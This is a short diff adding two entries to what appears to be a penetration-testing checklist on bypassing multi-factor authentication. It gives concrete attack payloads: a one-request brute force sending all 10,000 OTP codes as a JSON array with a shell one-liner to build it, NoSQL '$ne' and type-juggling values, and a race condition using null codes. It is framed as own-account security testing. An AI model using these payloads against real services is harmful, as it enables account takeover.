@@ -111,6 +111,25 @@ Also test: can backup codes be reused after exhaustion? Some apps regenerate pre
 4. If MFA skipped = device trust not bound to IP/UA = ATO from any location
 ```
 
+### Pattern 8: OTP as Array (`includes()` / `in` check)
+```
+Client sends {"otp": ["1234"]} or server does `if (!otp.includes(validOtp))`.
+Send every candidate in ONE request: {"otp": ["0000","0001",...,"9999"]}
+  seq -f '"%04g"' 0 9999 | paste -sd, | sed 's/^/[/;s/$/]/' > otp.json
+Also: {"otp": {"$ne": ""}}, {"otp": true}, {"otp": [validLookingValue, ...]}.
+Own account only; one request is the proof (rate-limit counter untouched).
+```
+
+### Pattern 9: Empty-Storage Race → `null` Match
+```
+Code that creates the OTP store first and writes the code later:
+  open(file,"w") → generate → send email → write(code)
+During the gap the stored value is "" / null. Fire /2fa (generate) and
+/validate with {"data": null} (or "") in parallel (Burp tab group, single-packet).
+Loose compare (`==`) of null/"" against empty content = bypass. Own account only;
+bounded tries (≤20 pairs).
+```
+
 ### MFA Chain Escalation
 ```
 Rate limit bypass + no lockout = ATO (Critical)
